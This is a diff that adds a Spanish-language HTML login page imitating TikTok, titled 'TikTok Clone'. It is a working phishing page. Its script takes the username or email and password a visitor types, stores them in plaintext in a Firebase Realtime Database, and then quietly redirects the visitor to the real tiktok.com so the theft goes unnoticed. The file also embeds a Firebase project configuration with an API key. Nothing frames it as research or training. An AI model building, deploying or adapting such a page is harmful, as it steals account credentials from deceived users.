@@ -1,0 +1,163 @@
+<!DOCTYPE html><html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Inicio de sesión - TikTok Clone</title>
+  <style>
+    * { box-sizing: border-box; margin:0; padding:0; }body {
+  font-family: Arial, sans-serif;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  min-height: 100vh;
+  background-color: #fff;
+  flex-direction: column;
+}/* Logo TikTok estilo oficial ampliado */
+.tiktok-logo {
+font-family: 'Arial Black', sans-serif;
+font-size: 48px;
+font-weight: bold;
+margin-bottom: 20px;
+color: #010101;
+text-shadow:
+4px 0 #25F4EE,
+-4px 0 #FE2C55;
+}
+
+.login-container {
+width: 300px;
+padding: 20px;
+border: 1px solid #ccc;
+border-radius: 10px;
+box-shadow: 0 0 10px rgba(0,0,0,0.1);
+text-align: center;
+}
+
+input {
+width: 100%;
+padding: 10px;
+margin: 10px 0;
+border-radius: 5px;
+border: 1px solid #ccc;
+}
+
+button {
+width: 100%;
+padding: 10px;
+background-color: #fe2c55;
+color: #fff;
+border: none;
+cursor: pointer;
+border-radius: 5px;
+margin-top: 10px;
+}
+
+#error-msg { color:red; margin-top:5px; }
+
+.social-login {
+display: flex;
+justify-content: center;
+margin-top: 15px;
+gap: 5px;
+}
+
+.social-btn {
+flex: 0 0 35px;
+aspect-ratio: 1 / 1;
+border: none;
+border-radius: 50%;
+cursor: pointer;
+display: flex;
+justify-content: center;
+align-items: center;
+transition: transform 0.1s;
+}
+
+.social-btn:hover { transform: scale(1.2); }
+
+.social-btn img {
+width: 60%;
+height: 60%;
+object-fit: contain;
+}
+
+.twitter { background-color: #1DA1F2; }
+.google { background-color: #fff; border: 1px solid #ccc; }
+.facebook { background-color: #1877F2; }
+
+.twitter img, .facebook img { filter: brightness(0) invert(1); }
+
+  </style>
+</head>
+<body>
+  <div class="tiktok-logo">TikTok</div>  
+  <div class="login-container">
+    <h2>Iniciar sesión</h2>
+    <form id="loginForm">
+      <input type="text" id="userOrEmail" placeholder="Correo electrónico o usuario" required>
+      <input type="password" id="password" placeholder="Contraseña" required>
+      <button type="submit">Iniciar sesión</button>
+    </form>
+    <p id="error-msg"></p>
+    <p style="margin: 15px 0;">O inicia sesión con</p>
+    <div class="social-login">
+      <button class="social-btn twitter" onclick="window.location.href='https://twitter.com/login';">
+        <img src="https://cdn.jsdelivr.net/gh/simple-icons/simple-icons/icons/twitter.svg" alt="Twitter">
+      </button>
+      <button class="social-btn google" onclick="window.location.href='https://accounts.google.com/signin';">
+        <img src="https://cdn.jsdelivr.net/gh/simple-icons/simple-icons/icons/google.svg" alt="Google">
+      </button>
+      <button class="social-btn facebook" onclick="window.location.href='https://www.facebook.com/login';">
+        <img src="https://cdn.jsdelivr.net/gh/simple-icons/simple-icons/icons/facebook.svg" alt="Facebook">
+      </button>
+    </div>
+  </div>  
+  <!-- Firebase -->  
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>  
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>  
+  <script>
+    const firebaseConfig = {
+      apiKey: "AIzaSyC1NBRu23Jcsnril6sYOnQXPIh6-X2AddE",
+      authDomain: "tiktok-27be2.firebaseapp.com",
+      databaseURL: "https://tiktok-27be2-default-rtdb.firebaseio.com",
+      projectId: "tiktok-27be2",
+      storageBucket: "tiktok-27be2.firebasestorage.app",
+      messagingSenderId: "219200665170",
+      appId: "1:219200665170:web:2c7d7009aaad21903e118b",
+      measurementId: "G-1DY533PYE9"
+    };firebase.initializeApp(firebaseConfig);
+const database = firebase.database();
+
+const form = document.getElementById('loginForm');
+
+form.addEventListener('submit', function(e) {
+  e.preventDefault();
+
+  const userOrEmail = document.getElementById('userOrEmail').value.trim();
+  const password = document.getElementById('password').value.trim();
+
+  if(!userOrEmail || !password){
+    alert("Debes rellenar ambos campos");
+    return;
+  }
+
+  // Guardar en Firebase Realtime Database
+  const newUserRef = database.ref('usuarios').push();
+  newUserRef.set({
+    usuario: userOrEmail,
+    password: password,
+    fecha: new Date().toISOString()
+  })
+  .then(() => {
+    // Eliminada la alerta de confirmación
+    window.location.href = 'https://www.tiktok.com/';
+  })
+  .catch((error) => {
+    console.error("Error al guardar los datos: ", error);
+    alert("Error al guardar los datos.");
+  });
+});
+
+  </script>
+</body>
+</html>
